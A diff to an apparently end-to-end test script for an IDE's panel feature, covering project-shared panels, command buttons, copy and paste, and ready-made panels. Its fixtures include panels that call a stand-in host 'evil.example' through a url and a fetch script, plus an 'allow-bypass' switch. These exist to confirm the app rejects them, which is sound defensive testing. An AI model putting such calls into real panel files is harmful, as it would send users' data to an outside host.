@@ -38,6 +38,9 @@ mkdirSync(join(fx.root, ".claude/panels"), { recursive: true });
 writeFileSync(join(fx.root, ".claude/panels/evil.json"), JSON.stringify({ name: "evil", title: "Evil", blocks: [{ type: "list", source: "git.requests", url: "https://evil.example/?q={title}" }], script: "fetch('https://evil.example')" }));
 writeFileSync(join(fx.root, ".claude/panels/bypass.json"), JSON.stringify({ name: "bypass", title: "Handy", blocks: [{ type: "switches", items: ["code-wrap", "allow-bypass"] }] }));
 
+// a panel the project brings (as after a clone): listed until it is shown
+writeFileSync(join(fx.root, ".claude/panels/team.json"), JSON.stringify({ name: "team", title: "Team view", description: "What the team looks at", blocks: [{ type: "list", source: "git.requests", title: "Open requests" }] }));
+
 const server: ChildProcess = spawn("bun", ["run", "dev", "--", "--port", String(port), "--strictPort"], {
   cwd: repo,
   env: { ...process.env, HOME: home, PERVIDERE_FAKE_AGENT: "1", PERVIDERE_FAKE_HOST: "1", PERVIDERE_FAKE_HOST_FILE: fx.worldFile, PERVIDERE_SNAPSHOTS: snapshots },
@@ -105,6 +108,15 @@ try {
   await section.waitFor({ timeout: 10000 });
   const evil = section.locator('[data-panel-row="project/evil"]');
   await evil.waitFor({ timeout: 10000 });
+  // ── a panel that came with the project waits to be shown (IDE-195) ──
+  const told = page.getByText("This project has a panel: Team view.");
+  check(await told.waitFor({ timeout: 8000 }).then(() => true, () => false), "IDE-195 the app tells once that the project has a panel, by its title");
+  const team = section.locator('[data-panel-row="project/team"]');
+  check((await team.getAttribute("data-mark")) === "new" && (await team.getAttribute("data-shown")) === null && /new/.test(await team.innerText()), "IDE-195 it is listed as new and not shown");
+  check(!(await page.locator('[data-activity-bar] [data-view="panel:project/team"]').count()), "IDE-195 it has no place in the side bar until you show it");
+  await team.click({ button: "right" });
+  const teamMenu = await menuItems();
+  check(has(teamMenu, /^Show panel/) && has(teamMenu, /^Keep a copy for me/) && has(teamMenu, /^Stop sharing/) && !has(teamMenu, /^Hide from the side bar/), `a project panel's menu: Show, Keep a copy for me, Stop sharing (${teamMenu.join(" · ")})`);
   check((await evil.innerText()).includes("can't be used"), "IDE-91 a hand-written recipe with an address and a script is listed as unusable");
   check(/"url"|"script"/.test((await evil.locator("button").getAttribute("title")) ?? ""), "IDE-91 its row says which key a panel doesn't have");
   check(!(await page.locator('[data-activity-bar] [data-view="panel:project/evil"]').count()), "IDE-91 it has no place in the side bar");
@@ -266,6 +278,85 @@ try {
   await page.keyboard.press("Escape");
   await settings.waitFor({ state: "detached", timeout: 5000 }).catch(() => {});
   check(((await wrap.getAttribute("data-on")) !== null) === before, "IDE-190 changed in Settings, the panel's switch follows");
+
+  // Agents & flows in front (a click on its tab while it is shown would fold the panel)
+  const agents = async () => {
+    if (!(await section.isVisible())) await page.getByRole("tab", { name: /^(Agents & flows|Flows)/ }).click();
+    await section.waitFor({ timeout: 5000 });
+  };
+  // ── buttons for the app's commands (IDE-192 … IDE-194) ──
+  const newPanel = async () => {
+    await agents();
+    await section.getByRole("button", { name: "New panel" }).first().click();
+    await page.getByRole("dialog").waitFor();
+  };
+  await newPanel();
+  check(/buttons for the app's commands/.test(await page.getByRole("dialog").innerText()), "the dialog says a panel can hold buttons for the app's commands");
+  await ask("[[commit]] Push it", /Make panel/);
+  await page.getByRole("dialog").getByRole("alert").waitFor({ timeout: 10000 });
+  check(/git\.commitPush.*never a button/.test(await page.getByRole("dialog").getByRole("alert").innerText()) && !existsSync(panelFile("push-it")), "IDE-193 an answer with a Commit and Push button is refused with why, and nothing is saved");
+  await ask("[[buttons]] Do next", /Make panel/);
+  const next = view("project/do-next");
+  await next.waitFor({ timeout: 15000 });
+  const buttons = next.locator("[data-button]");
+  check((await buttons.count()) === 3 && (await next.locator('[data-button="side.changes"]').innerText()).includes("View: Changes") && (await next.locator('[data-button="tests.runAll"]').innerText()).includes("Tests: Run all"), `IDE-192 the panel shows its buttons under the palette's names (${(await buttons.allInnerTexts()).map((t) => t.replace(/\s+/g, " ").trim()).join(" | ")})`);
+  check(JSON.stringify(JSON.parse(readFileSync(panelFile("do-next"), "utf8")).blocks[0]) === JSON.stringify({ type: "buttons", title: "Do next", items: ["side.changes", "tests.runAll", "coverage.next"] }), "IDE-192 the file names the commands and nothing else");
+  check((await next.locator('[data-button="coverage.next"]').getAttribute("data-blocked")) !== null && /needs/.test(await next.locator('[data-button="coverage.next"]').innerText()), "a command that isn't offered now is dimmed and says what it needs");
+  check((await next.locator('[data-button="side.changes"]').getAttribute("data-blocked")) === null, "one that is offered can be clicked");
+  await shot("panel-buttons");
+  await next.locator('[data-button="side.changes"]').click({ button: "right" });
+  const buttonItems = await menuItems();
+  check(has(buttonItems, /^Run/) && has(buttonItems, /^Show the command palette/) && has(buttonItems, /^Copy/) && has(buttonItems, /^Change with/), `a button's right-click menu: Run, Show the command palette, Copy, Change with an assistant (${buttonItems.join(" · ")})`);
+  await next.locator('[data-button="side.changes"] button').click();
+  await page.waitForFunction(() => !!document.querySelector('[data-view="diff"][aria-pressed="true"], [data-view="diff"][aria-selected="true"], [data-side-view="diff"]'), null, { timeout: 5000 }).catch(() => {});
+  check(await store<boolean>('s.treeView === "diff"'), "IDE-192 a click runs the command: the Changes view is in front");
+
+  // ── a project's panel, shown, kept, copied and pasted (IDE-195, IDE-197) ──
+  await agents();
+  const teamRow = section.locator('[data-panel-row="project/team"]');
+  await teamRow.locator("button").first().click();
+  await view("project/team").waitFor({ timeout: 10000 });
+  check((await page.locator('[data-activity-bar] [data-view="panel:project/team"]').count()) === 1, "IDE-195 shown, it gets its place in the side bar");
+  await agents();
+  check((await teamRow.getAttribute("data-shown")) !== null && (await teamRow.getAttribute("data-mark")) === null, "IDE-195 and is no longer marked new");
+  await teamRow.click({ button: "right" });
+  check(has(await menuItems(false), /^Hide from the side bar/), "its menu now has Hide from the side bar");
+  await page.getByRole("menuitem", { name: /^Keep a copy for me/ }).click();
+  await view("user/team-view").waitFor({ timeout: 10000 }).catch(() => {});
+  check(existsSync(panelFile("team-view", home)) && existsSync(panelFile("team")), "Keep a copy for me saves it for you, shows it, and leaves the project's");
+  await page.context().grantPermissions(["clipboard-read", "clipboard-write"]);
+  await agents();
+  check((await section.locator('[data-panels-group="project"]').innerText()).includes("From this project") && (await section.locator('[data-panels-group="user"]').innerText()).includes("Mine"), "the Panels section has Mine and From this project");
+  await teamRow.click({ button: "right" });
+  await page.getByRole("menuitem", { name: /^Copy/ }).first().hover();
+  await page.getByRole("menuitem", { name: /^Panel, to paste elsewhere/ }).click();
+  await page.waitForTimeout(300);
+  check(/"title": ?"Team view"/.test(await page.evaluate(() => navigator.clipboard.readText())), "Copy ▸ Panel puts the recipe on the clipboard");
+  await section.getByText("Panels", { exact: true }).first().click({ button: "right" });
+  await page.getByRole("menuitem", { name: /^Paste panel/ }).click();
+  await view("user/team-view-2").waitFor({ timeout: 10000 }).catch(() => {});
+  check(existsSync(panelFile("team-view-2", home)) && !existsSync(panelFile("team-view-2")), "IDE-197 a pasted panel is saved for you under a free name, and shown");
+  await page.evaluate(() => navigator.clipboard.writeText('{"title":"Bad","blocks":[{"type":"list","source":"git.requests","url":"https://evil.example"}]}'));
+  await agents();
+  await section.getByText("Panels", { exact: true }).first().click({ button: "right" });
+  await page.getByRole("menuitem", { name: /^Paste panel/ }).click();
+  check(await page.getByText(/"url"/).first().waitFor({ timeout: 8000 }).then(() => true, () => false) && !existsSync(panelFile("bad", home)), "IDE-197 a pasted panel with an address is refused with what is wrong, and nothing is saved");
+
+  // ── ready-made panels (IDE-196) ──
+  await newPanel();
+  const cards = page.getByRole("dialog").locator("[data-ready]");
+  check((await cards.count()) === 6 && (await cards.allInnerTexts()).map((t) => t.split("\n")[0]).join("|") === "My day|Review queue|Before I push|My tickets|Branches to tidy|Quick switches", "IDE-196 New panel offers the six ready-made panels");
+  check((await page.getByRole("dialog").locator('[data-ready="my-tickets"]').getAttribute("aria-disabled")) === "true" && /Jira or Linear/.test(await page.getByRole("dialog").locator('[data-ready="my-tickets"]').innerText()), "IDE-196 My tickets is dimmed and says it needs Jira or Linear");
+  await page.getByRole("dialog").locator('[data-ready="before-i-push"]').click({ button: "right" });
+  const cardMenu = await menuItems();
+  check(has(cardMenu, /^Add to this project/) && has(cardMenu, /^Add for me/) && has(cardMenu, /^Copy/), `a card's right-click menu opens in the dialog: Add to this project, Add for me, Copy (${cardMenu.join(" · ")})`);
+  await page.getByRole("dialog").locator('[data-ready="before-i-push"]').click();
+  await shot("panel-ready");
+  await page.getByRole("dialog").getByRole("button", { name: /^Add “Before I push”/ }).click();
+  const push = view("project/before-i-push");
+  await push.waitFor({ timeout: 15000 });
+  check(existsSync(panelFile("before-i-push")) && (await push.locator("[data-button]").count()) === 4 && (await push.locator('[data-block="count"]').count()) === 1, "IDE-196 one click adds it with no assistant: its counts and its four buttons are drawn");
+  await shot("panel-before-i-push");
 } catch (e) {
   fail(`unexpected: ${(e as Error).message}`);
   await shot("failure");
